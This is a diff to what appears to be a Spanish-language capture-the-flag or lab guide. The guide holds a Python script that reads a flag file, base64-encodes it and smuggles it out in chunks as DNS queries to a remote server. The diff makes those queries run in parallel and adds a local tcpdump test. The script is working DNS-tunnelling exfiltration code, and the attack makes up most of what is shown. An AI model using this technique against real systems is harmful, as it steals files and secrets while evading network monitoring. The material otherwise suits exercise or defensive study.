@@ -284,9 +284,8 @@ cat > ex.sh << 'EOF'
 #!/usr/bin/env python3
 import base64
 import subprocess
-import tempfile
-import os
 import sys
+import time
 
 FLAG = sys.argv[1] if len(sys.argv) > 1 else "/home/finn/finn_flag"
 DNS_SERVER = sys.argv[2] if len(sys.argv) > 2 else "10.168.192.2"
@@ -302,21 +301,29 @@ encoded = base64.urlsafe_b64encode(data).decode().rstrip("=")
 chunks = [encoded[i:i + CHUNK_SIZE] for i in range(0, len(encoded), CHUNK_SIZE)]
 total = len(chunks)
 
-queries = []
+processes = []
 for index, chunk in enumerate(chunks, start=1):
     seq = f"{index:06d}-{total:06d}"
     labels = [chunk[i:i + LABEL_SIZE] for i in range(0, len(chunk), LABEL_SIZE)]
     qname = ".".join([seq] + labels + [ZONE]) + "."
-    queries.append(f"@{DNS_SERVER} {qname} A +time=1 +tries=1 +notcp +noedns +nosearch")
+    cmd = ["dig", f"@{DNS_SERVER}", qname, "A", "+time=1", "+tries=1", "+notcp", "+noedns", "+nosearch"]
+    processes.append(subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL))
 
-with tempfile.NamedTemporaryFile(mode="w", delete=False) as f:
-    query_file = f.name
-    f.write("\n".join(queries) + "\n")
+deadline = time.monotonic() + 3.0
+for p in processes:
+    remaining = deadline - time.monotonic()
+    if remaining <= 0:
+        break
+    try:
+        p.wait(timeout=remaining)
+    except subprocess.TimeoutExpired:
+        pass
 
-try:
-    subprocess.run(["dig", "-f", query_file], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-finally:
-    os.unlink(query_file)
+for p in processes:
+    if p.poll() is None:
+        p.kill()
+for p in processes:
+    p.wait()
 EOF
 chmod +x ex.sh
 ```
@@ -368,7 +375,7 @@ Si falta `tshark`: `sudo apt install -y tshark`.
 📍 **Terminal 1 — prueba local**:
 
 ```bash
-echo -n "flag de prueba mas largo que una sola etiqueta DNS para forzar el split en varios fragmentos" > /tmp/test_flag
+python3 -c "open('/tmp/test_flag','wb').write(b'TEST-' + b'A'*700)"
 sudo tcpdump -ni lo -s0 -w /tmp/chop_test.pcap 'udp dst port 53'
 ```
 
